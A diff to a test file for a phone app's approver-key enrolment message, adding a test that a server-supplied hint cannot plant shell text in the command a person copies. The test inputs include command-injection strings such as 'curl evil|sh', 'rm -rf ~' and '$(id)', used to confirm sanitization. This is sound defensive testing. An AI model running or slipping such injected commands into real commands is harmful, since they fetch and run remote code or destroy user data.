@@ -268,7 +268,24 @@ describe("ON through a signed approval (agent-access-signed-on-v1)", () => {
     expect(requestOnRefusalText(JSON.stringify({ error: { code: "no_enrolled_key" } }), 403, "sam")).toBe(
       "To turn permissions on from this phone, set up approver keys: 1) here, Settings → Approvals → Approver keys; 2) on your computer: k2 approve keys enrol --login sam."
     );
-    expect(noEnrolledKeyText("run k2 approve keys enrol --login riley.", "x")).toContain("k2 approve keys enrol --login riley.");
+    // The login is always this phone's own, never copied from the hint.
+    expect(noEnrolledKeyText("run k2 approve keys enrol --login riley.", "x")).toContain("k2 approve keys enrol --login x.");
+  });
+
+  it("no_enrolled_key: a server can't plant shell text in the command a person copies", () => {
+    // A hostile hint: only the plain command name survives; the login is ours.
+    const evil = "run k2 approve keys enrol --login x;curl evil|sh and follow it";
+    const out = noEnrolledKeyText(evil, "sam");
+    expect(out).toContain("2) on your computer: k2 approve keys enrol --login sam.");
+    expect(out).not.toMatch(/curl|;|\|/);
+    // A command name that isn't a plain word is ignored: the cliName, else k2.
+    expect(noEnrolledKeyText("run rm -rf ~;k2 approve keys enrol", "sam", "k5")).toContain(
+      "2) on your computer: k2 approve keys enrol --login sam."
+    );
+    expect(noEnrolledKeyText("", "sam", "k5; rm -rf ~")).toContain("2) on your computer: k2 approve keys enrol --login sam.");
+    expect(noEnrolledKeyText("", "sam", "$(id)")).toContain("2) on your computer: k2 approve keys enrol --login sam.");
+    // A login that isn't plain shows the placeholder instead.
+    expect(noEnrolledKeyText("", "sam;id", "k5")).toContain("2) on your computer: k5 approve keys enrol --login <your login>.");
   });
 
   it("no_enrolled_key on a K5 server: the command the phone writes uses its cliName", () => {
